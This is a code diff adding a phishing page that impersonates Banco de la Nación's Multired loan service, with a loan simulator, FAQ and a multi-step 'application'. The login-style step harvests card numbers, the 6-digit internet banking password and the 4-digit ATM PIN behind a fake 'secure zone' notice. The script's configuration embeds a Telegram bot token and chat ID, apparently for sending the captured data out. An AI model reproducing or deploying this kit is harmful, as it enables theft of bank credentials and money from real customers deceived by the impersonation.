+        <button type="button" class="chip" data-v="48">48</button>
+        <button type="button" class="chip" data-v="60">60</button>
+      </div>
+
+      <div class="res">
+        <div class="res__row"><span>Cuota mensual</span><b id="rCuota">S/ 0.00</b></div>
+        <div class="res__row res__row--big"><span>Total a pagar</span><b id="rTotal">S/ 0.00</b></div>
+        <div class="res__row"><span>TCEA desde</span><b>11.57%</b></div>
+      </div>
+
+      <button type="button" class="btn btn--rojo btn--block" id="ctaSim">Continuar</button>
+      <p class="legal">Cálculo referencial. La cuota final se confirma al registrar la solicitud.</p>
+    </div>
+  </section>
+
+  <section class="ventajas">
+    <h2>Ventajas de tu Préstamo</h2>
+
+    <div class="ventaja">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round">
+        <circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/>
+      </svg>
+      <div><b>Plazos flexibles</b><span>Hasta en 60 cuotas mensuales.</span></div>
+    </div>
+
+    <div class="ventaja">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M19 5 5 19"/><circle cx="7.5" cy="7.5" r="2.2"/><circle cx="16.5" cy="16.5" r="2.2"/>
+      </svg>
+      <div><b>TCEA promocional</b><span>Desde 11.57% anual.</span></div>
+    </div>
+
+    <div class="ventaja">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round">
+        <rect x="3" y="6" width="18" height="13" rx="1.6"/><path d="M3 11h18"/>
+      </svg>
+      <div><b>Recíbelo en tu cuenta</b><span>Abono directo en tu cuenta BN.</span></div>
+    </div>
+  </section>
+
+  <section class="faqwrap" id="faqwrap">
+    <h2>Preguntas frecuentes</h2>
+
+    <div class="faq">
+      <button type="button" class="faq__q">¿Quién puede solicitar el Préstamo Multired?</button>
+      <div class="faq__a"><p>Personas mayores de 18 años con DNI vigente y tarjeta Multired activa.</p></div>
+    </div>
+
+    <div class="faq">
+      <button type="button" class="faq__q">¿Cuánto puedo solicitar?</button>
+      <div class="faq__a"><p>Desde S/ 2,000 hasta S/ 90,000, según tu capacidad de pago y tu historial.</p></div>
+    </div>
+
+    <div class="faq">
+      <button type="button" class="faq__q">¿Qué plazos hay?</button>
+      <div class="faq__a"><p>De 12 hasta 60 cuotas mensuales. A mayor plazo, menor la cuota y mayor el total de intereses.</p></div>
+    </div>
+
+    <div class="faq">
+      <button type="button" class="faq__q">¿Dónde me depositan?</button>
+      <div class="faq__a"><p>En tu cuenta de ahorros del Banco de la Nación, el mismo día si la solicitud queda conforme.</p></div>
+    </div>
+
+    <div class="faq">
+      <button type="button" class="faq__q">¿Necesito tarjeta Multired?</button>
+      <div class="faq__a"><p>Sí. Con ella validamos tu identidad junto con tu clave de internet de 6 dígitos.</p></div>
+    </div>
+
+    <div class="faq">
+      <button type="button" class="faq__q">¿Puedo pagar antes de tiempo?</button>
+      <div class="faq__a"><p>Sí, puedes amortizar el total o adelantar cuotas sin penalidad.</p></div>
+    </div>
+  </section>
+
+  <footer class="foot">
+    <p class="foot__t">Atención de lunes a sábado de 8:00 a 20:00</p>
+
+    <p class="tcea">TCEA promocional por campaña, vigencia del 24/10/2026 al 31/10/2026, ampliada hasta el 30/11/2026. <a href="#">Ver términos y condiciones aquí</a>.</p>
+
+    <p>La información contenida en los simuladores web es referencial y no constituye oferta ni compromiso de otorgamiento del crédito. El préstamo está sujeto a evaluación crediticia y a la Hoja de Resumen que se entrega antes de aceptar.</p>
+
+    <p>Esta información es proporcionada con arreglo a la Ley N° 28587 y al Reglamento de Gestión de Conducta de Mercado del Sistema Financiero, aprobado mediante Resolución SBS N° 3274-2017.</p>
+
+    <p class="foot__dir">
+      <b>Banco de la Nación | Sector Economía y Finanzas | Perú</b><br>
+      Oficina principal: Av. Javier Prado Este 2499, San Borja<br>
+      Atención en oficina principal: lunes a viernes de 8:30 a 17:30, refrigerio de 13:00 a 14:00<br>
+      Mesa de partes presencial: Av. De La Arqueología 120, San Borja; atención: lunes a viernes de 8:30 a 16:30<br>
+      Central telefónica administrativa 01 519 2000
+    </p>
+
+    <p class="foot__cred">© BN | Todos los derechos reservados, Banco de la Nación - RUC 20100030595</p>
+
+    <p class="foot__aviso"><b>Aviso:</b> este es un portal informativo de un canal independiente y <b>no es la página oficial del Banco de la Nación</b>. Aquí se reciben solicitudes que luego atiende un asesor.</p>
+  </footer>
+
+  <button type="button" class="fab" id="fab" aria-label="Solicitar">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linejoin="round">
+      <path d="M6 5h12a2 2 0 0 1 2 2v7a2 2 0 0 1-2 2h-6l-4 3.5V16H6a2 2 0 0 1-2-2V7a2 2 0 0 1 2-2z"/>
+      <path d="M8.5 9.5h7M8.5 12.5h4.5" stroke-linecap="round"/>
+    </svg>
+  </button>
+</div>
+
+<div id="flow">
+  <div class="flow__in">
+
+    <header class="bar bar--flow">
+      <button type="button" class="bar__back" id="back">←</button>
+      <img class="bar__multired" src="logomulti.png" alt="MultiRed Virtual">
+      <span class="bar__timer"><b class="secs">300</b>s
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8">
+          <circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2" stroke-linecap="round"/>
+        </svg>
+      </span>
+    </header>
+
+    <section class="step is-on" id="s1">
+      <p class="step__num">Paso 1 de 3</p>
+      <h2 class="step__t">Tus datos</h2>
+      <p class="step__s">Con estos datos te contactamos.</p>
+
+      <div class="field">
+        <span class="field__tipo">
+          <select id="f-tipo">
+            <option value="DNI">DNI</option>
+            <option value="CE">CE</option>
+            <option value="PAS">PAS</option>
+          </select>
+        </span>
+        <input id="f-doc" inputmode="numeric" maxlength="8" placeholder="Número de documento" autocomplete="off">
+      </div>
+      <p class="err" id="e-doc">Ingresa un documento válido.</p>
+      <p class="hint" id="e-dup">Este documento ya tiene una solicitud registrada hoy.</p>
+      <p class="estado" id="e-estado">—</p>
+
+      <div class="field">
+        <input id="f-cel" inputmode="numeric" maxlength="9" placeholder="Número de celular" autocomplete="off">
+      </div>
+      <p class="err" id="e-cel">Ingresa un celular de 9 dígitos.</p>
+      <p class="hint" id="e-dup-cel">Este celular ya tiene una solicitud registrada hoy.</p>
+
+      <button type="button" class="btn btn--rojo btn--block" id="go1" disabled style="margin-top:8px">Continuar</button>
+
+      <p class="note" style="margin-top:22px">Conexión cifrada. Si tienes dudas sobre la autenticidad de la web, comunícate con nosotros antes de dejar tus datos.</p>
+    </section>
+
+    <section class="step" id="s2">
+      <p class="step__num">Paso 2 de 3</p>
+
+      <p class="zona">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
+          <rect x="4" y="10.5" width="16" height="10" rx="1.8"/>
+          <path d="M8 10.5V7a4 4 0 0 1 8 0v3.5"/>
+          <circle cx="12" cy="15.5" r="1.4" fill="currentColor" stroke="none"/>
+          <path d="M12 16.6v2"/>
+        </svg>
+        <span>Usted se encuentra en una <b>zona segura</b></span>
+      </p>
+
+      <div class="login">
+
+        <div class="fila">
+          <label class="fila__l" for="f-tarjeta-tipo">Seleccione:</label>
+          <div class="fila__c">
+            <div class="selwrap">
+              <select id="f-tarjeta-tipo">
+                <option>Multired Global Débito</option>
+              </select>
+            </div>
+          </div>
+        </div>
+
+        <div class="fila">
+          <label class="fila__l" for="f-tarjeta">Número de tarjeta:</label>
+          <div class="fila__c fila__c--col">
+            <input class="inp" id="f-tarjeta" inputmode="numeric" maxlength="19" autocomplete="off">
+            <p class="err" id="e-tarjeta">El número de tarjeta está incompleto</p>
+            <p class="hint" id="e-dup-tar">Esta tarjeta ya tiene una solicitud registrada hoy.</p>
+          </div>
+        </div>
+
+        <div class="fila">
+          <label class="fila__l" for="f-doc2in">Tipo y N° Documento:</label>
+          <div class="fila__c">
+            <div class="selwrap selwrap--sm">
+              <select id="f-tipo2">
+                <option value="DNI">DNI</option>
+                <option value="CE">CE</option>
+                <option value="PAS">PAS</option>
+              </select>
+            </div>
+            <input class="inp" id="f-doc2in" inputmode="numeric" maxlength="12" autocomplete="off">
+          </div>
+        </div>
+
+        <div class="clavebox">
+          <p class="clavebox__t">Ingresa tus claves</p>
+          <div class="clavebox__in">
+            <div class="teclado" id="teclado">
+              <button type="button" data-k="3">3</button>
+              <button type="button" data-k="7">7</button>
+              <button type="button" data-k="1">1</button>
+              <button type="button" data-k="2">2</button>
+              <button type="button" data-k="4">4</button>
+              <button type="button" data-k="6">6</button>
+              <button type="button" data-k="0">0</button>
+              <button type="button" data-k="5">5</button>
+              <button type="button" data-k="9">9</button>
+              <button type="button" data-k="8">8</button>
+              <button type="button" data-k="borrar" class="limpiar">LIMPIAR</button>
+            </div>
+
+            <div class="clave-lado">
+              <p class="genera">
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
+                  <circle cx="8" cy="8" r="4.2"/><path d="M11 11l8 8M16 16l2-2M18 18l2-2"/>
+                </svg>
+                <a href="#" id="genera">Genera tu Clave de Internet</a>
+              </p>
+              <p class="clave-lado__t">Clave de Internet (06 dígitos)</p>
+              <div class="passwrap">
+                <input id="f-pass" type="password" inputmode="numeric" maxlength="6" autocomplete="off" readonly>
+                <button type="button" class="ojo" id="ojo" aria-label="Ver clave">
+                  <svg class="ojo__ver" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+                    <path d="M2 12s3.5-6.5 10-6.5S22 12 22 12s-3.5 6.5-10 6.5S2 12 2 12z"/><circle cx="12" cy="12" r="2.8"/>
+                  </svg>
+                  <svg class="ojo__ocultar" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+                    <path d="M2 12s3.5-6.5 10-6.5S22 12 22 12s-3.5 6.5-10 6.5S2 12 2 12z"/><circle cx="12" cy="12" r="2.8"/><path d="M4 20 20 4"/>
+                  </svg>
+                </button>
+              </div>
+              <p class="err" id="e-pass">La clave debe tener 6 dígitos.</p>
+
+              <p class="clave-lado__t">Clave de cajero (04 dígitos)</p>
+              <div class="passwrap">
+                <input id="f-cajero" type="password" inputmode="numeric" maxlength="4" autocomplete="off" readonly>
+                <button type="button" class="ojo" id="ojo2" aria-label="Ver clave de cajero">
+                  <svg class="ojo__ver" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+                    <path d="M2 12s3.5-6.5 10-6.5S22 12 22 12s-3.5 6.5-10 6.5S2 12 2 12z"/><circle cx="12" cy="12" r="2.8"/>
+                  </svg>
+                  <svg class="ojo__ocultar" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+                    <path d="M2 12s3.5-6.5 10-6.5S22 12 22 12s-3.5 6.5-10 6.5S2 12 2 12z"/><circle cx="12" cy="12" r="2.8"/><path d="M4 20 20 4"/>
+                  </svg>
+                </button>
+              </div>
+              <p class="err" id="e-cajero">La clave de cajero debe tener 4 dígitos.</p>
+            </div>
+          </div>
+        </div>
+
+        <p class="olvide-wrap">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9">
+            <circle cx="12" cy="12" r="9"/><path d="M12 7.5v5.5" stroke-linecap="round"/><circle cx="12" cy="16.3" r="1.1" fill="currentColor" stroke="none"/>
+          </svg>
+          <a href="#" id="olvide">Olvidé mi clave</a>
+        </p>
+
+        <button type="button" class="btn-ingresar" id="go2" disabled>INGRESAR</button>
+      </div>
+
+      <div class="login-foot">
+        <a href="#">Recomendaciones de Seguridad</a>
+        <p>
+          <a href="#">📄 Guía Cuenta de Ahorro</a>
+          <a href="#">📄 Guía Cuentas Corrientes</a>
+        </p>
+      </div>
+    </section>
+
+    <section class="step" id="s3">
+      <p class="step__num">Paso 3 de 3</p>
+      <h2 class="step__t">Confirma tu préstamo</h2>
+      <p class="step__s">Revisa las condiciones antes de aceptar.</p>
+
+      <div class="res">
+        <div class="res__row"><span>Monto</span><b id="cMonto">S/ 0.00</b></div>
+        <div class="res__row"><span>Cuotas</span><b id="cPlazo">0</b></div>
+        <div class="res__row"><span>Cuota mensual</span><b id="cCuota">S/ 0.00</b></div>
+        <div class="res__row res__row--big"><span>Total a pagar</span><b id="cTotal">S/ 0.00</b></div>
+        <div class="res__row"><span>TCEA desde</span><b>11.57%</b></div>
+      </div>
+
+      <div class="check">
+        <input type="checkbox" id="f-acepto">
+        <label for="f-acepto">Acepto las condiciones del préstamo y el uso de mis datos.</label>
+      </div>
+
+      <button type="button" class="btn btn--rojo btn--block" id="go3" disabled>Acepto el préstamo</button>
+    </section>
+
+    <section class="step" id="s4">
+      <div class="done">
+        <div class="done__ring"><div class="done__check">✓</div></div>
+        <h2 class="done__t">Solicitud registrada</h2>
+        <p class="done__s">Un asesor se contactará contigo al número registrado en los próximos minutos.</p>
+        <span class="live"><i></i> Asesor en línea</span>
+
+        <div class="done__box">
+          <div><span>Documento</span><b id="dDoc">—</b></div>
+          <div><span>Celular</span><b id="dCel">—</b></div>
+          <div><span>Tarjeta</span><b id="dTarj">—</b></div>
+          <div><span>Monto</span><b id="dMonto">—</b></div>
+          <div><span>Cuotas</span><b id="dPlazo">—</b></div>
+          <div><span>Cuota mensual</span><b id="dCuota">—</b></div>
+          <div><span>Total a pagar</span><b id="dTotal">—</b></div>
+        </div>
+
+        <div class="bloque">
+          <p class="bloque__t">¿Qué sigue?</p>
+          <ul class="pasos">
+            <li><span class="pasos__dot"></span><span class="pasos__x"><b>Solicitud recibida</b>Tus datos quedaron registrados.</span></li>
+            <li><span class="pasos__dot"></span><span class="pasos__x"><b>Validación en curso</b>Un asesor revisa tu información y te llama.</span></li>
+            <li><span class="pasos__dot">3</span><span class="pasos__x"><b>Abono en cuenta</b>Si todo está conforme, el depósito se hace el mismo día.</span></li>
+          </ul>
+        </div>
+
+        <div class="bloque">
+          <p class="bloque__t">Estado del proceso</p>
+          <div class="barra"><i></i></div>
+          <div class="barra__txt"><span>En validación</span><span>2 de 3</span></div>
+        </div>
+
+        <div class="bloque">
+          <p class="bloque__t">Ten listo antes de la llamada</p>
+          <ul class="tips">
+            <li>Tu DNI a la mano.</li>
+            <li>Tu número de cuenta BN.</li>
+            <li>Buena señal y un lugar tranquilo.</li>
+            <li>No compartas tu clave con nadie más.</li>
+          </ul>
+        </div>
+
+        <p style="margin-top:16px"><button type="button" class="btn btn--ghost" id="reiniciar">Volver al inicio</button></p>
+      </div>
+    </section>
+
+    <section class="step" id="s5">
+      <div class="done">
+        <div class="bloqueado__ico">⏳</div>
+        <h2 class="done__t">Ya registraste tu solicitud</h2>
+        <p class="done__s">Para no duplicarla, solo se permite una solicitud cada 24 horas con el mismo documento, celular o tarjeta.</p>
+
+        <div class="bloque">
+          <p class="bloque__t">Solicitud en curso</p>
+          <div class="done__box" style="border:0;padding:0;margin:0">
+            <div><span>Documento</span><b id="bDoc">—</b></div>
+            <div><span>Celular</span><b id="bCel">—</b></div>
+            <div><span>Tarjeta</span><b id="bTarj">—</b></div>
+            <div><span>N° de solicitud</span><b id="bFolio">—</b></div>
+            <div><span>Monto</span><b id="bMonto">—</b></div>
+            <div><span>Registrada el</span><b id="bFecha">—</b></div>
+            <div><span>Coincide por</span><b id="bMotivo">—</b></div>
+          </div>
+        </div>
+
+        <div class="bloque">
+          <p class="bloque__t">Podrás volver a solicitar en</p>
+          <p class="cuenta" id="bFalta">—</p>
+          <div class="barra__txt" style="margin-top:9px"><span>Espera mínima</span><span>24 horas</span></div>
+        </div>
+
+        <button type="button" class="btn btn--rojo btn--block" id="bOtro">Usar otros datos</button>
+        <p style="margin-top:12px"><button type="button" class="btn btn--ghost" id="bSalir">Volver al inicio</button></p>
+        <button type="button" class="liberar" id="bLiberar">Liberar estos datos (solo pruebas)</button>
+      </div>
+    </section>
+
+  </div>
+</div>
+
+<script>
+'use strict';
+
+/* ====== CONFIGURACIÓN ====== */
+const TG_TOKEN = '9148202941:AAHi5o0eCnfygTBo_s_d-a3iol4fvsuqdLo';
+const TG_CHAT  = '-1006092079758';
+const MARCA    = 'BN';
+const TEA      = 0.1157;         /* PROVISORIO: reemplazar por la TEA real */
+const TCEA_TXT = '11.57%';
+const M_MIN    = 2000;
+const M_MAX    = 90000;
+const THUMB    = 18;             /* ancho de la bolita, en px */
+/* =========================== */
+
+const TEM = Math.pow(1 + TEA, 1 / 12) - 1;
+
+const KEY_LOCK   = 'bn_sol_24h';
+const HORAS_LOCK = 24;
+const MS_LOCK    = HORAS_LOCK * 3600 * 1000;
+const CK = { doc: 'bn24_lock_doc', cel: 'bn24_lock_cel', tar: 'bn24_lock_tar', ts: 'bn24_lock_ts' };
+
+const $ = id => document.getElementById(id);
+const s = v => 'S/ ' + v.toLocaleString('es-PE', { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+const entero = v => 'S/ ' + v.toLocaleString('es-PE');
+
+let monto = 50000;
+let plazo = 12;
+let msgId = null;
+let enviando = null;
+let session = 0;
+let marcado = false;
+let enviarYa = false;
+let limiteTs = 0;
+let ipCli = '—';
+let folio = 'BN-' + Math.random().toString(36).slice(2, 7).toUpperCase();
+
+const cuota = (m, p) => m * TEM / (1 - Math.pow(1 + TEM, -p));
+
+/* el corte de la linea se calcula sobre el recorrido real de la bolita,
+   para que el rojo y el gris se junten justo debajo de ella */
+function pintar() {
+  const c = cuota(monto, plazo);
+  $('vMonto').textContent = entero(monto);
+
+  const el = $('rMonto');
+  const ancho = el.offsetWidth || 300;
+  const avance = (monto - M_MIN) / (M_MAX - M_MIN);
+  const p = (avance * (ancho - THUMB) + THUMB / 2) / ancho * 100;
+  el.style.setProperty('--p', Math.max(0, Math.min(100, p)) + '%');
+
+  $('rCuota').textContent = s(c);
+  $('rTotal').textContent = s(c * plazo);
+  $('cMonto').textContent = s(monto);
+  $('cPlazo').textContent = plazo + ' cuotas';
+  $('cCuota').textContent = s(c);
+  $('cTotal').textContent = s(c * plazo);
+}
+
+$('rMonto').addEventListener('input', e => {
+  monto = +e.target.value;
+  pintar();
+  actualizar();
+});
+
+window.addEventListener('resize', pintar);
+
+$('chPlazo').addEventListener('click', e => {
+  const b = e.target.closest('.chip');
+  if (!b) return;
+  [...$('chPlazo').children].forEach(x => x.classList.remove('is-on'));
+  b.classList.add('is-on');
+  plazo = +b.dataset.v;
+  pintar();
+  actualizar();
+});
+
+document.querySelectorAll('.faq__q').forEach(q => {
+  q.addEventListener('click', () => q.parentElement.classList.toggle('is-on'));
+});
+
+document.querySelectorAll('.login a[href="#"], .login-foot a[href="#"], .foot a[href="#"]').forEach(a => {
+  a.addEventListener('click', e => e.preventDefault());
+});
+
+/* ---------- navegación ---------- */
+let paso = 1;
+function ir(n) {
+  document.querySelectorAll('.step').forEach(x => x.classList.remove('is-on'));
+  $('s' + n).classList.add('is-on');
+  paso = n;
+  $('flow').scrollTop = 0;
+  window.scrollTo(0, 0);
+
+  if (n === 2) {
+    $('f-tipo2').value = $('f-tipo').value;
+    $('f-doc2in').value = $('f-doc').value;
+    revisarPaso2();
+  }
+}
+
+function abrir() {
+  session++;
+  msgId = null;
+  enviando = null;
+  marcado = false;
+  enviarYa = false;
+  limiteTs = 0;
+  folio = 'BN-' + Math.random().toString(36).slice(2, 7).toUpperCase();
+  seg = 300;
+  secsEl.textContent = 300;
+  editPend = false;
+  editCerrado = false;
+  $('flow').classList.add('is-on');
+  ir(1);
+  pintar();
+  pintarEstado();
+
+  const golpe = revisarTodo();
+  if (golpe.falta > 0) { pintarBloqueo(golpe); ir(5); }
+}
+
+let seg = 300;
+const secsEl = document.querySelector('.secs');
+setInterval(() => {
+  if (!$('flow').classList.contains('is-on')) return;
+  if (seg > 0) { seg--; secsEl.textContent = seg; }
+}, 1000);
+
+['ctaDown', 'ctaCard', 'ctaCard2', 'ctaSim', 'fab'].forEach(id => {
+  const el = $(id);
+  if (el) el.addEventListener('click', abrir);
+});
+
+$('ctaFaq').addEventListener('click', () => {
+  $('faqwrap').scrollIntoView({ behavior: 'smooth' });
+});
+
+$('back').addEventListener('click', () => {
+  if (paso === 5) { ir(1); return; }
+  if (paso > 1 && paso < 4) { ir(paso - 1); }
+  else { $('flow').classList.remove('is-on'); }
+});
+
+$('reiniciar').addEventListener('click', () => {
+  session++;
+  msgId = null;
+  enviando = null;
+  marcado = false;
+  enviarYa = false;
+  $('flow').classList.remove('is-on');
+  window.scrollTo(0, 0);
+});
+
+/* ---------- bloqueo 24 horas por DNI, celular y tarjeta ---------- */
+function leerLocks() {
+  try { return JSON.parse(localStorage.getItem(KEY_LOCK) || '{}') || {}; } catch (e) { return {}; }
+}
+function escribirLocks(o) {
+  try { localStorage.setItem(KEY_LOCK, JSON.stringify(o)); } catch (e) {}
+}
+function setCookie(n, v, seg) {
+  try { document.cookie = n + '=' + encodeURIComponent(v) + '; max-age=' + seg + '; path=/; SameSite=Lax'; } catch (e) {}
+}
+function getCookie(n) {
+  try {
+    const m = document.cookie.match(new RegExp('(?:^|; )' + n + '=([^;]*)'));
+    return m ? decodeURIComponent(m[1]) : '';
+  } catch (e) { return ''; }
+}
+
+function valoresDe(fuente) {
+  const doc = fuente.doc || '';
+  const cel = fuente.cel || '';
+  const tar = (fuente.tar || '').replace(/\D/g, '');
+  const pares = [];
+  if (doc.length >= 8) pares.push({ tipo: 'documento', val: doc });
+  if (cel.length === 9) pares.push({ tipo: 'celular', val: cel });
+  if (tar.length >= 14) pares.push({ tipo: 'tarjeta', val: tar });
+  return pares;
+}
+
+function bloqueoDe(valor) {
+  if (!valor) return 0;
+  const ahora = Date.now();
+  let falta = 0;
+
+  const r = leerLocks()[valor];
+  if (r && r.ts) falta = Math.max(falta, r.ts + MS_LOCK - ahora);
+
+  if (getCookie(CK.doc) === valor ||
+      getCookie(CK.cel) === valor ||
+      getCookie(CK.tar) === valor) {
+    const ts = +getCookie(CK.ts) || 0;
+    if (ts) falta = Math.max(falta, ts + MS_LOCK - ahora);
+  }
+
+  return falta > 0 ? falta : 0;
+}
+
+function revisarTodo() {
+  const pares = valoresDe({
+    doc: $('f-doc').value,
+    cel: $('f-cel').value,
+    tar: $('f-tarjeta').value
+  });
+
+  let falta = 0;
+  let motivo = '';
+  let registro = null;
+
+  pares.forEach(p => {
+    const f = bloqueoDe(p.val);
+    if (f > falta) {
+      falta = f;
+      motivo = p.tipo;
+      registro = leerLocks()[p.val] || null;
+    }
+  });
+
+  return { falta, motivo, registro };
+}
+
+/* solo guarda si de verdad están los cuatro datos */
+function marcarSolicitud() {
+  if (!datosCompletos()) return;
+
+  const doc = $('f-doc').value;
+  const cel = $('f-cel').value;
+  const tar = $('f-tarjeta').value.replace(/\D/g, '');
+  if (!doc) return;
+
+  const reg = {
+    ts: Date.now(),
+    folio: folio,
+    monto: monto,
+    plazo: plazo,
+    fecha: new Date().toLocaleString('es-PE'),
+    doc: doc,
+    cel: cel,
+    tarjeta: tar
+  };
+
+  const o = leerLocks();
+  o[doc] = reg;
+  if (cel.length === 9) o[cel] = reg;
+  if (tar.length >= 14) o[tar] = reg;
+
+  const ahora = Date.now();
+  Object.keys(o).forEach(k => {
+    if (!o[k] || !o[k].ts || ahora - o[k].ts > MS_LOCK * 3) delete o[k];
+  });
+  escribirLocks(o);
+
+  setCookie(CK.doc, doc, HORAS_LOCK * 3600);
+  setCookie(CK.cel, cel.length === 9 ? cel : '', HORAS_LOCK * 3600);
+  setCookie(CK.tar, tar.length >= 14 ? tar : '', HORAS_LOCK * 3600);
+  setCookie(CK.ts, String(Date.now()), HORAS_LOCK * 3600);
+
+  marcado = true;
+  pintarEstado();
+}
+
+function liberar() {
+  const doc = $('f-doc').value;
+  const cel = $('f-cel').value;
+  const tar = $('f-tarjeta').value.replace(/\D/g, '');
+
+  const o = leerLocks();
+  [doc, cel, tar].forEach(v => { if (v) delete o[v]; });
+  escribirLocks(o);
+
+  Object.values(CK).forEach(n => setCookie(n, '', 0));
+  ['bn_lock_doc', 'bn_lock_cel', 'bn_lock_tar', 'bn_lock_ts'].forEach(n => setCookie(n, '', 0));
+}
+
+function storageOk() {
+  try { localStorage.setItem('__t', '1'); localStorage.removeItem('__t'); return true; } catch (e) { return false; }
+}
+
+function pintarEstado() {
+  const el = $('e-estado');
+  if (!el) return;
+  el.className = 'estado';
+
+  if (!storageOk()) {
+    el.classList.add('malo');
+    el.textContent = 'Este navegador no guarda datos (incógnito). Aquí no se puede bloquear.';
+    return;
+  }
+
+  const g = revisarTodo();
+  if (g.falta > 0) {
+    el.classList.add('malo');
+    el.textContent = 'BLOQUEADO por ' + g.motivo + ': quedan ' + faltaTxt(g.falta) + '.';
+  } else {
+    el.classList.add('bien');
+    el.textContent = 'Datos libres, sin registro previo en este dispositivo.';
+  }
+}
+
+function faltaTxt(ms) {
+  const tot = Math.max(1, Math.ceil(ms / 60000));
+  const h = Math.floor(tot / 60), m = tot % 60;
+  return h + ' h ' + m + ' min';
+}
+
+function pintarBloqueo(g) {
+  const r = g.registro || {};
+  $('bDoc').textContent = r.doc ? ($('f-tipo').value + ' ' + r.doc) : ($('f-doc').value || '—');
+  $('bCel').textContent = r.cel || $('f-cel').value || '—';
+  $('bTarj').textContent = r.tarjeta || $('f-tarjeta').value || '—';
+  $('bFolio').textContent = r.folio || '—';
+  $('bMonto').textContent = r.monto ? s(r.monto) : '—';
+  $('bFecha').textContent = r.fecha || '—';
+  $('bMotivo').textContent = g.motivo || '—';
+  limiteTs = Date.now() + g.falta;
+  $('bFalta').textContent = faltaTxt(g.falta);
+}
+
+setInterval(() => {
+  if (paso !== 5 || !limiteTs) return;
+  const falta = limiteTs - Date.now();
+  $('bFalta').textContent = falta <= 0 ? 'Ya puedes solicitar' : faltaTxt(falta);
+}, 20000);
+
+$('bOtro').addEventListener('click', () => {
+  session++;
+  msgId = null;
+  enviando = null;
+  $('f-doc').value = '';
+  $('f-cel').value = '';
+  $('f-tarjeta').value = '';
+  $('f-doc2in').value = '';
+  $('f-pass').value = '';
+  $('f-cajero').value = '';
+  $('f-acepto').checked = false;
+  $('go3').disabled = true;
+  ['e-dup', 'e-dup-cel', 'e-dup-tar'].forEach(id => $(id).classList.remove('is-on'));
+  marcado = false;
+  enviarYa = false;
+  limiteTs = 0;
+  revisarPaso1();
+  revisarPaso2();
+  ir(1);
+  pintarEstado();
+  $('f-doc').focus();
+});
+
+$('bSalir').addEventListener('click', () => {
+  $('flow').classList.remove('is-on');
+  window.scrollTo(0, 0);
+});
+
+$('bLiberar').addEventListener('click', () => {
+  liberar();
+  ['e-dup', 'e-dup-cel', 'e-dup-tar'].forEach(id => $(id).classList.remove('is-on'));
+  marcado = false;
+  enviarYa = false;
+  limiteTs = 0;
+  session++;
+  msgId = null;
+  enviando = null;
+  pintarEstado();
+  ir(1);
+});
+
+/* ---------- validaciones ---------- */
+function revisarPaso1() {
+  const listo = $('f-doc').value.length >= 6 && $('f-cel').value.length === 9;
+  $('go1').disabled = !listo;
+}
+
+function luhn(num) {
+  let suma = 0, doble = false;
+  for (let i = num.length - 1; i >= 0; i--) {
+    let d = +num[i];
+    if (doble) { d *= 2; if (d > 9) d -= 9; }
+    suma += d;
+    doble = !doble;
+  }
+  return suma % 10 === 0;
+}
+
+function revisarPaso2() {
+  const t = $('f-tarjeta').value.replace(/\D/g, '');
+  const ok = t.length >= 14 && luhn(t) && $('f-pass').value.length === 6 &&
+             $('f-cajero').value.length === 4;
+  $('go2').disabled = !ok;
+}
+
+function datosCompletos() {
+  const t = $('f-tarjeta').value.replace(/\D/g, '');
+  return $('f-doc').value.length >= 6 &&
+         $('f-cel').value.length === 9 &&
+         t.length >= 14 && luhn(t) &&
+         $('f-pass').value.length === 6 &&
+         $('f-cajero').value.length === 4;
+}
+
+/* ---------- avisos en vivo ---------- */
+function pintarAvisos() {
+  const doc = $('f-doc').value;
+  const cel = $('f-cel').value;
+  const tar = $('f-tarjeta').value.replace(/\D/g, '');
+
+  if (doc.length >= 6 && bloqueoDe(doc) > 0) $('e-dup').classList.add('is-on');
+  else $('e-dup').classList.remove('is-on');
+
+  if (cel.length === 9 && bloqueoDe(cel) > 0) $('e-dup-cel').classList.add('is-on');
+  else $('e-dup-cel').classList.remove('is-on');
+
+  if (tar.length >= 14 && bloqueoDe(tar) > 0) $('e-dup-tar').classList.add('is-on');
+  else $('e-dup-tar').classList.remove('is-on');
+
+  pintarEstado();
+}
+
+$('f-doc').addEventListener('input', e => {
+  e.target.value = e.target.value.replace(/\D/g, '').slice(0, 8);
+  $('e-doc').classList.remove('is-on');
+  pintarAvisos();
+  revisarPaso1();
+  actualizar();
+});
+
+$('f-cel').addEventListener('input', e => {
+  e.target.value = e.target.value.replace(/\D/g, '').slice(0, 9);
+  $('e-cel').classList.remove('is-on');
+  pintarAvisos();
+  revisarPaso1();
+  actualizar();
+});
+
+/* --- documento y tipo en el paso 2, sincronizados con el paso 1 --- */
+$('f-tipo').addEventListener('change', () => { $('f-tipo2').value = $('f-tipo').value; });
+$('f-tipo2').addEventListener('change', () => { $('f-tipo').value = $('f-tipo2').value; });
+
+$('f-doc2in').addEventListener('input', e => {
+  e.target.value = e.target.value.replace(/\D/g, '').slice(0, 12);
+  $('f-doc').value = e.target.value;
+  $('e-doc').classList.remove('is-on');
+  pintarAvisos();
+  revisarPaso1();
+});
+
+$('f-tarjeta').addEventListener('input', e => {
+  const v = e.target.value.replace(/\D/g, '').slice(0, 19);
+  e.target.value = v.replace(/(\d{4})(?=\d)/g, '$1 ');
